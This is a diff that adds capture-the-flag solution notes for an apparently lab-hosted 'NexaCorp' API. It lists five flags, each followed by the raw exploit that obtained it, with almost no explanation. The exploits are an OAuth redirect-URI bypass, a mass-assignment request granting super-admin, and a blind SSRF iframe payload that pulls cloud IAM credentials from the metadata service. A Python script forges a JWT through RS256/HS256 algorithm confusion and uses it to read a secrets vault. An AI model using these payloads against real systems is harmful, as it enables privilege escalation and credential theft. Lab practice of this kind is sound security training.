@@ -1,0 +1,61 @@
+Flag 1: r3c0n_js_bund13_gr4phql_l34k
+
+recon token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJwdXJwb3NlIjoib2F1dGhfaW5pdCIsImlhdCI6MTc3Nzk1MTYyMSwiZXhwIjoxNzc4MDM4MDIxfQ.5srs5SmLjmKuuKZ_IdON8DKrs7Rrif5jKUQYERAQbIo
+
+Flag 2: 04uth_r3d1r3ct_ur1_byp4ss
+
+curl -X POST http://nexacorp.ine.local:8090/oauth/token \
+-H "Content-Type: application/x-www-form-urlencoded" \
+-d "grant_type=authorization_code&code=6cd36de829c2403a9afffd84389933dc&client_id=nexacorp-prod&redirect_uri=https://app.nexacorp.io/callback"
+
+Flag 3: m4ss_4ss1gn_pr1v_3sc4l4t10n
+
+curl -X PUT http://nexacorp.ine.local:8090/api/v2/users/me \
+-H "Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMDAzIiwiaXNzIjoiaHR0cHM6Ly9hdXRoLm5leGFjb3JwLmlvIiwiYXVkIjoibmV4YWNvcnAtcHJvZCIsImlhdCI6MTc3Nzk1MjU1OCwiZXhwIjoxNzc3OTgxMzU4fQ.lT62QBZHeDXzJuyBKqpqQuWBziF8kc1MkkJ-pNiE1xw" \
+-H "Content-Type: application/json" \
+-d '{
+  "displayName": "Hacker",
+  "email": "hacker@nexacorp.local",
+  "role": "super-admin",
+  "isAdmin": true
+}'
+
+Flag 4: bl1nd_ssrf_pdf_r3nd3r_3xf1l
+
+curl -X POST http://nexacorp.ine.local:8090/api/v2/reports/generate \
+-H "Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMDAzIiwiaXNzIjoiaHR0cHM6Ly9hdXRoLm5leGFjb3JwLmlvIiwiYXVkIjoibmV4YWNvcnAtcHJvZCIsImlhdCI6MTc3Nzk1MjU1OCwiZXhwIjoxNzc3OTgxMzU4fQ.lT62QBZHeDXzJuyBKqpqQuWBziF8kc1MkkJ-pNiE1xw" \
+-H "Content-Type: application/json" \
+-d '{
+  "template": "<html><body><iframe src=\"http://169.254.169.254/latest/meta-data/iam/security-credentials/nexacorp-prod-role\"></iframe></body></html>"
+}'
+
+Flag 5: jwt_4lg0_c0nfus10n_rs2hs
+
+
+cat << 'EOF' > forge.py
+import hmac
+import hashlib
+import base64
+
+x5c_b64 = "LS0tLS1CRUdJTiBQVUJMSUMgS0VZLS0tLS0KTUlJQklqQU5CZ2txaGtpRzl3MEJBUUVGQUFPQ0FROEFNSUlCQ2dLQ0FRRUExVXNWS1ZTb1JSY3pJdm5pL0crRgpjZHJQblVKT25WSjZqK2JxM2EwUnlsR1hCVStpWi9FZWp4c1RRQm44RFoyZlpXdVhLcW1JOHJtYUV1bmFnNmh6CjdBeFZFakhDSGJZeFNGdndKbEpLRm9HbjhDb1lQdVBpTjhMM1VCRHhCWHNoSks3L0dSUHNXRmhRSUNpWStQbzgKLzUzOVV2UWt0RzUrRmJHTDFVNlhmN21yRmVML3F3Y3RZQkI1VmhTaFVoWjhia3NFTUdXb2JJWlNFSGRwanVLdQptRFdFbEZ1QlVmZWtqNVVwRU1sb3lrNnZnWndQZjZRcVVEMGVUckdnaDU1Rk04eDBZT0RtZXNMR2VHc1JUbWRYCit6d2lKZjlBSGlVd2Y2NGFNMjdDSUNJbGNKVXZaV1RCbHZaUmFyYzdTaGhTOFZFakd3TnZLejNYRit1QTkwUkcKclFJREFRQUIKLS0tLS1FTkQgUFVCTElDIEtFWS0tLS0tCg=="
+public_key = base64.b64decode(x5c_b64)
+
+header = '{"alg":"HS256","typ":"JWT"}'
+payload = '{"role":"super-admin"}'
+
+def b64url(s):
+    return base64.urlsafe_b64encode(s).replace(b'=', b'').decode('utf-8')
+
+unsigned_token = b64url(header.encode()) + "." + b64url(payload.encode())
+
+sig = hmac.new(public_key, unsigned_token.encode(), hashlib.sha256).digest()
+jwt = unsigned_token + "." + b64url(sig)
+
+print("\n[*] YOUR FORGED JWT:\n")
+print(jwt)
+print("\n")
+EOF
+
+
+curl -X GET http://nexacorp.ine.local:8090/api/vault/critical-secrets \
+-H "Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoic3VwZXItYWRtaW4ifQ.aQsoHeLWRTiDx7XVE44BOeeDbs2fy2KuL-KFnra9lHA"
